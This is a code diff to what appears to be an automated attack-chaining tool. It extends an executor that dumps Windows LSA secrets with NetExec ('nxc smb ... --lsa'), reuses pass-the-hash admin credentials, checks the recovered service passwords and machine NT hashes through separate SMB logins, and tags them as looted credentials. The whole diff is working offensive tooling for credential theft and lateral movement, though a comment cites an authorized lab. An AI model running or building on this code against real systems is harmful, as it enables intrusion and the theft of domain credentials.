@@ -44,7 +44,7 @@ def parse_lsa_credentials(output: str) -> list[SecretReveal]:
 
 class LSADumpExecutor(SAMDumpExecutor):
     technique = "LSA-DUMP"
-    accepts_local_auth = False  # inherited SAM argv is not a validated local handoff
+    accepts_local_auth = True  # PTH's proved host-admin hash stays bound to its member
     verified_recipe = True  # an authorized lab member host: LSA read and two independent SMB logins
     recipe_ref = ("nxc smb <member> <admin auth> --lsa; parse service password and "
                   "machine NT hash; verify each through a separate SMB login")
@@ -52,6 +52,11 @@ class LSADumpExecutor(SAMDumpExecutor):
     def steps_preview(self, ctx, finding, params) -> list[str]:
         return ["nxc smb <target_host> <auth> --lsa (LSA secret read)",
                 "nxc smb <target_host> <recovered auth> (verify each credential)"]
+
+    def chain_pre(self, ctx, finding) -> frozenset:
+        host = finding.host or ""
+        return (self.pre | frozenset({states.local_admin_for(host)})
+                if host else self.pre)
 
     def read_argv(self, ctx, host: str, *, dump: bool) -> list[str] | None:
         argv = super().read_argv(ctx, host, dump=False)
@@ -77,7 +82,9 @@ class LSADumpExecutor(SAMDumpExecutor):
             gate.update(classifier="approved", op="lsa_dump")
         argv = self.read_argv(ctx, host, dump=True)
         if argv is None:
-            artifact["errors"].append("missing_auth")
+            bound_host = (ctx.input_caps or {}).get("local_auth_host") or ctx.config.local_auth_host
+            artifact["errors"].append(
+                "local_credential_host_mismatch" if bound_host else "missing_auth")
             return artifact
         output_dir = Path(ctx.output_dir)
         output_dir.mkdir(parents=True, exist_ok=True)
@@ -137,4 +144,10 @@ class LSADumpExecutor(SAMDumpExecutor):
                 state=states.S_NT_HASH_CREDS, channel=CAP_NT_HASH,
                 value=usable_hash.value, principal=usable_hash.principal,
                 domain=usable_hash.domain, source_technique=self.technique))
+        usable = next((cap for cap in products if getattr(cap, "auth_usable", False)), None)
+        if usable:
+            products.append(Capability(
+                state=states.S_LOOTED_CREDS, channel=usable.channel,
+                value=usable.value, principal=usable.principal,
+                domain=usable.domain, source_technique=self.technique))
         return products
